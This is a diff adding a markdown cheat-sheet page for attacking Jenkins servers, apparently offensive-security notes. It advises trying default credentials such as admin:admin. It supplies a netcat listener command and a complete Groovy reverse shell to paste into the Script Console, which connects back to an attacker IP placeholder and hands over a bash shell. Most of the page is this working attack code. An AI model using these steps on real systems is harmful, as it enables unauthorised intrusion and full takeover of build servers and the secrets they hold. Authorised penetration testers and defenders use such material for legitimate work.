@@ -1,0 +1,21 @@
+# Jenkins
+
+- Always test default/common credentials first (`admin:admin`, `jenkins:jenkins`, `root:root`).
+- **Manage Jenkins > Script Console** allows executing arbitrary Groovy scripts for RCE.
+
+## Groovy Reverse Shell
+
+Start a listener:
+
+```bash
+nc -lvnp 8044
+```
+
+Run in Script Console:
+
+```groovy
+String host="<ATTACKER_IP>";
+int port=8044;
+String cmd="/bin/bash";
+Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
+```
